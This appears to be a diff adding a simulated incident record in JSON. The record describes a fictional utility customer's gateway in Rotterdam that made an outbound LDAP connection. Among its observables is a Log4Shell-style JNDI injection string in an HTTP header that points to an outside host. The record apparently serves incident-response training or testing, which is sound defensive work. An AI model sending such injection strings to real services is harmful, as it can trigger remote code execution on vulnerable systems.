@@ -1,0 +1,15 @@
+{
+  "id": "INC-0007",
+  "simulated": true,
+  "reportedAt": "<set at injection time, UTC>",
+  "reporter": "Customer SOC (fictional utility customer)",
+  "releaseId": "nw-gateway@3.1",
+  "deviceId": "NWG31-00417",
+  "country": "NL",
+  "city": "Rotterdam",
+  "summary": "Outbound LDAP connection from gateway to an unknown host; HTTP header X-Device-Name contained '${jndi:ldap://' string.",
+  "observables": [
+    "X-Device-Name: ${jndi:ldap://203.0.113.77/a}",
+    "outbound tcp/389 to 203.0.113.77"
+  ]
+}
